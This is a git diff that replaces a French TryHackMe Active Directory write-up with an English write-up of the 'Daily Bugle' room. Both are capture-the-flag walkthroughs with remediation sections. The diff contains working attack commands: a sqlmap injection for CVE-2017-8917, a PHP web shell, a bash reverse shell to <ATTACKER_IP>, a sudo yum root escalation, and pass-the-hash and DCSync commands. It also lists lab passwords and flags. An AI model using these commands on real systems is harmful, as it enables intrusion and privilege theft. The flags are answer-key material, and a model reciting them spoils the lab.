@@ -1,170 +1,229 @@
-# Attacktive Directory — TryHackMe
+# Daily Bugle — TryHackMe Write-up
 
-> **Compromission complète d'un domaine Active Directory**, d'une simple adresse IP jusqu'au contrôle total du domaine.
-> Difficulté : **Medium** · Thème : **Active Directory** · Auteur : **Faycel Zidi**
+> **Platform:** TryHackMe · **Difficulty:** Hard · **Path:** Offensive Security / OSCP
+> **Author:** Sarra Zidi · [github.com/sarrazidi](https://github.com/sarrazidi)
+>
+> *This is my own hands-on solution, with my own screenshots. I referenced public
+> write-ups to learn the methodology (see Sources), then reproduced and documented
+> everything myself.*
 
----
-
-## Résumé
-
-Depuis une simple adresse IP, sans aucun identifiant de départ, on prend le contrôle total du domaine `spookysec.local`.
-
-**Chaîne d'attaque :** énumération → ASREPRoasting → cassage de hash → accès SMB → DCSync → Pass-the-Hash.
-
-Chaque étape exploite une **mauvaise configuration**, pas une faille logicielle.
-
-**Outils :** `nmap`, `enum4linux-ng`, `kerbrute`, `impacket` (GetNPUsers, secretsdump), `john`, `smbmap`, `smbclient`, `evil-winrm`.
+A full external-to-root compromise of a Joomla web server: SQL injection on
+Joomla 3.7.0 (CVE-2017-8917), credential extraction, offline hash cracking,
+authenticated remote code execution through a malicious template, and a Linux
+privilege escalation via a misconfigured `sudo` entry.
 
 ---
 
-## 1. Reconnaissance (nmap)
+## Summary
 
-- **Le déclencheur :** je n'ai qu'une adresse IP. Première question : « à quoi ai-je affaire ? ».
-- **Pourquoi :** nmap révèle les services ouverts ; voir les ports 88 / 389 / 445 ensemble = signature d'un contrôleur de domaine AD.
-- **Résultat :** confirmation que c'est un domaine Active Directory → je vais jouer sur Kerberos (88) et SMB (445).
+| Phase | Technique |
+|-------|-----------|
+| Recon | `nmap` service/version scan |
+| Enumeration | `joomscan` → Joomla 3.7.0 fingerprint |
+| Initial access | SQL injection (CVE-2017-8917) → user credentials |
+| Credential access | `john` cracking of a bcrypt hash |
+| Execution | Joomla admin → template edit → PHP web shell → reverse shell |
+| Lateral movement | Password reuse found in a config file |
+| Privilege escalation | `sudo yum` abuse (GTFOBins) → root |
+
+**Kill chain (MITRE ATT&CK):**
+`T1595` Active Scanning → `T1190` Exploit Public-Facing Application →
+`T1110.002` Password Cracking → `T1505.003` Web Shell →
+`T1552.001` Credentials in Files → `T1548.003` Sudo Abuse.
+
+---
+
+## 1. Reconnaissance
+
+Scan the target to identify exposed services.
 
 ```bash
-echo "10.112.154.196 spookysec.local" | sudo tee -a /etc/hosts
-nmap -p53,80,88,135,139,389,445,464,593,636,3268,3269,3389 -A spookysec.local
+nmap -sC -sV -oN nmap_initial.txt <TARGET_IP>
 ```
+
+Three open ports: **22** (SSH), **80** (HTTP / Joomla), **3306** (MySQL). The web
+application is the primary attack surface.
 
 ---
 
-## 2. Énumération SMB (enum4linux-ng)
+## 2. Web Enumeration
 
-- **Le déclencheur :** le port 445 (SMB) est ouvert ; SMB est souvent bavard → première source d'info gratuite.
-- **Pourquoi :** récolter le maximum avant d'attaquer (nom de domaine, machine, utilisateurs).
-- **Résultat :** j'obtiens le nom du domaine `THM-AD`, mais **pas** la liste des utilisateurs → je devrai passer par une autre méthode.
+Fingerprint the CMS and look for a public exploit.
 
 ```bash
-enum4linux-ng -A spookysec.local
+joomscan -u http://<TARGET_IP>
+searchsploit joomla 3.7.0
 ```
 
-![Énumération SMB](02-enum4linux.png)
+The site runs **Joomla 3.7.0**, vulnerable to **CVE-2017-8917**, an
+unauthenticated SQL injection in the `com_fields` component.
 
 ---
 
-## 3. Énumération des utilisateurs (kerbrute)
+## 3. Exploitation — SQL Injection (CVE-2017-8917)
 
-- **Le déclencheur :** l'énumération SMB anonyme n'a pas donné d'utilisateurs ; or je ne peux rien attaquer sans noms.
-- **Pourquoi :** `kerbrute` interroge Kerberos (port 88) pour valider des noms, sans tester de mot de passe (discret).
-- **Résultat :** 16 utilisateurs valides. Par leur nom, `svc-admin` (compte de service) et `backup` (droits probables) attirent l'attention.
+The injectable parameter is `list[fullordering]`. I forced the error-based
+technique (`--technique=E`) because it is the one that works here and it is
+instant, instead of waiting on the slow blind techniques.
 
 ```bash
-wget https://raw.githubusercontent.com/Sq00ky/attacktive-directory-tools/master/userlist.txt -O userlist.txt
-kerbrute userenum --dc spookysec.local -d spookysec.local userlist.txt
+sqlmap -u "http://<TARGET_IP>/index.php?option=com_fields&view=fields&layout=modal&list[fullordering]=updatexml" \
+  -p "list[fullordering]" --dbms=mysql --technique=E \
+  -D joomla -T "#__users" -C username,password --dump
 ```
 
-![Énumération des utilisateurs](03-kerbrute.png)
+The super-user `jonah` and his bcrypt hash are dumped.
+
+![sqlmap dumping the Joomla users table](screenshots/01-sqli-dump.png)
 
 ---
 
-## 4. ASREPRoasting (GetNPUsers)
+## 4. Credential Access — Cracking the Hash
 
-- **Le déclencheur :** j'ai des noms mais aucun mot de passe. Y a-t-il un compte sans pré-authentification Kerberos ?
-- **Pourquoi :** un tel compte permet de récupérer un hash de mot de passe sans rien connaître au départ.
-- **Résultat :** `svc-admin` est vulnérable → je récupère son hash AS-REP.
+The hash starts with `$2y$`, so it is **bcrypt**.
 
 ```bash
-GetNPUsers.py spookysec.local/svc-admin -no-pass -dc-ip 10.112.154.196 | tee hash.txt
+john cred.txt --wordlist=/usr/share/wordlists/rockyou.txt --format=bcrypt
 ```
 
-![ASREPRoasting](04-asreproast.png)
+Password recovered: **`spiderman123`**.
+
+![john cracking the bcrypt hash](screenshots/02-hash-cracked.png)
 
 ---
 
-## 5. Cassage du hash (John the Ripper)
+## 5. Initial Foothold — Web Shell
 
-- **Le déclencheur :** un hash n'est pas un mot de passe ; un hash Kerberos ne peut **pas** être « passé », il doit être cassé.
-- **Pourquoi :** John teste des milliers de mots hors-ligne (aucune alerte côté cible) jusqu'à retrouver le bon.
-- **Résultat :** mot de passe trouvé → `svc-admin : management2005`. Leçon : mot de passe trop faible.
+Logged in to the Joomla back office as `jonah:spiderman123`, then edited the
+Protostar template's `error.php` and inserted a PHP web shell on the first line:
+
+```php
+<?php system($_GET['cmd']);
+```
+
+Triggering it confirms remote code execution as the Apache service account:
+
+```
+http://<TARGET_IP>/templates/protostar/error.php?cmd=id
+```
+
+![web shell returning uid=48(apache)](screenshots/03-webshell-rce.png)
+
+---
+
+## 6. Reverse Shell
+
+Started a listener, then triggered a reverse shell through the web shell
+(URL-encoded payload):
 
 ```bash
-wget https://raw.githubusercontent.com/Sq00ky/attacktive-directory-tools/master/passwordlist.txt -O passwordlist.txt
-john --wordlist=passwordlist.txt hash.txt
+# attacker
+nc -nvlp 4444
+
+# payload sent via error.php?cmd=
+bash -c 'bash -i >& /dev/tcp/<ATTACKER_IP>/4444 0>&1'
 ```
 
-![Cassage du hash](05-john.png)
+Caught the interactive shell as `apache`:
+
+![reverse shell connected as apache](screenshots/04-reverse-shell.png)
 
 ---
 
-## 6. Accès SMB et compte backup
+## 7. Lateral Movement
 
-- **Le déclencheur :** nouveau compte (`svc-admin`) → je re-teste les partages, cette fois **authentifié**.
-- **Pourquoi :** les partages contiennent souvent des fichiers sensibles oubliés par les admins.
-- **Résultat :** un fichier d'identifiants (caché en Base64, **pas** chiffré) révèle le compte `backup : backup2517860`.
+Searched the Joomla configuration file for stored credentials:
 
 ```bash
-smbmap -H spookysec.local -u svc-admin -p management2005
-smbclient //spookysec.local/backup -U svc-admin   # smb: \> get backup_credentials.txt
-base64 -d backup_credentials.txt
+cat /var/www/html/configuration.php | grep -i pass
 ```
 
-![Partages SMB](06a-smbmap.png)
+Found a database password — `nv5uz9r3ZEDzVjNu` — that had been **reused** for the
+system user `jjameson`:
 
-![Décodage Base64](06b-base64.png)
+![password found in configuration.php](screenshots/05-config-password.png)
 
-> **Note :** Base64 n'est **pas** du chiffrement, juste un encodage décodable par n'importe qui. Stocker un mot de passe en Base64 ne le protège pas.
-
----
-
-## 7. Élévation de privilèges — DCSync (secretsdump)
-
-- **Le déclencheur :** nouveau compte `backup` → quels droits spéciaux a-t-il ? Un compte « backup » a souvent le droit de réplication.
-- **Pourquoi :** ce droit permet de se faire passer pour un contrôleur et de demander **tous** les hashes du domaine.
-- **Résultat :** extraction du hash NT de l'Administrateur (et de tous les comptes).
+Switched user and grabbed the user flag:
 
 ```bash
-secretsdump.py backup:backup2517860@spookysec.local -just-dc
+su jjameson        # password: nv5uz9r3ZEDzVjNu
+cat /home/jjameson/user.txt
 ```
 
-![DCSync](07-dcsync.png)
+![su jjameson and the user flag](screenshots/06-user-flag.png)
+
+**🚩 User flag:** `27a260fe3cba712cfdedb1c86d80442e`
 
 ---
 
-## 8. Accès final — Pass-the-Hash (evil-winrm)
+## 8. Privilege Escalation — `sudo yum`
 
-- **Le déclencheur :** j'ai le hash NT de l'Administrateur, mais pas son mot de passe. Sous Windows, ce n'est pas un obstacle.
-- **Pourquoi :** un hash NT suffit à s'authentifier (NTLM) ; le Pass-the-Hash marche **même si le mot de passe est incassable**.
-- **Résultat :** session Administrateur du domaine → compromission complète + les 3 flags.
+`jjameson` can run `yum` as root with no password. `yum` loads Python plugins,
+and because it runs as root, a malicious plugin spawns a root shell
+([GTFOBins](https://gtfobins.github.io/gtfobins/yum/)).
 
 ```bash
-evil-winrm -i spookysec.local -u administrator -H 0e0363213e37b94221497260b0bcb4fc
+sudo -l
+
+TF=$(mktemp -d)
+cat >$TF/x<<EOF
+[main]
+plugins=1
+pluginpath=$TF
+pluginconfpath=$TF
+EOF
+cat >$TF/y.conf<<EOF
+[main]
+enabled=1
+EOF
+cat >$TF/y.py<<EOF
+import os
+import yum
+from yum.plugins import PluginYumExit, TYPE_CORE, TYPE_INTERACTIVE
+requires_api_version='2.1'
+def init_hook(conduit):
+    os.execl('/bin/sh','/bin/sh')
+EOF
+sudo yum -c $TF/x --enableplugin=y
+
+cat /root/root.txt
 ```
 
-![Session Administrateur](08a-evilwinrm.png)
+Root shell obtained (`uid=0`):
+
+![root shell and the root flag](screenshots/07-root-flag.png)
+
+**🚩 Root flag:** `eec3d53292b1821868266858d7fa6f79`
 
 ---
 
-## Le fil rouge de l'attaque
+## Captured Data
 
-```
-Reconnaissance (nmap)
- └─ Énumération SMB  →  domaine THM-AD
-     └─ Énumération users (kerbrute)  →  svc-admin, backup
-         └─ ASREPRoast  →  hash de svc-admin
-             └─ Cassage (John)  →  management2005
-                 └─ Partage SMB  →  compte backup (Base64)
-                     └─ DCSync  →  hash NT de l'Administrateur
-                         └─ Pass-the-Hash  →  Administrateur du domaine
-```
-
-Chaque étape **nourrit** la suivante. L'attaque ne repose sur aucune vulnérabilité logicielle, uniquement sur des **mauvaises configurations**.
+| Item | Value |
+|------|-------|
+| Joomla version | `3.7.0` (CVE-2017-8917) |
+| Joomla admin | `jonah` / `spiderman123` |
+| Reused config/system password | `nv5uz9r3ZEDzVjNu` |
+| User flag | `27a260fe3cba712cfdedb1c86d80442e` |
+| Root flag | `eec3d53292b1821868266858d7fa6f79` |
 
 ---
 
-## Côté défense (Blue Team)
+## Remediation
 
-| Faille exploitée | Contre-mesure |
-|---|---|
-| Pré-authentification Kerberos désactivée | Activer la pré-auth sur tous les comptes |
-| Mot de passe de service faible | Mots de passe longs/aléatoires, comptes gMSA |
-| Identifiants stockés dans un partage | Jamais de secrets en clair/Base64 sur un partage |
-| Droit de réplication (DCSync) mal attribué | Restreindre la réplication aux seuls contrôleurs |
-| Pass-the-Hash possible | Surveiller NTLM, appliquer le *tiering* administratif |
+1. **Patch the CMS** — Joomla 3.7.0 has a public critical SQLi.
+2. **Do not expose MySQL** to the internet; bind to localhost / firewall it.
+3. **Enforce strong passwords** — `jonah`'s password was in `rockyou.txt`.
+4. **Never reuse credentials**, and restrict permissions on config files.
+5. **Least-privilege sudo** — `yum` as root with `NOPASSWD` is trivially abusable.
 
 ---
 
-## Ce que j'ai appris
+## Sources
 
-*(À compléter avec mes propres mots : ce qui m'a marqué, ce que j'ai compris sur Active Directory, ce qui m'a bloqué et comment je l'ai résolu.)*
+This write-up is my own work, executed and verified in the TryHackMe lab. I used
+these public resources to learn the methodology:
+
+- GTFOBins — `yum` privilege escalation: https://gtfobins.github.io/gtfobins/yum/
+- Exploit-DB — Joomla 3.7.0 SQLi (CVE-2017-8917)
+- Community TryHackMe / OSCP write-ups for the general approach
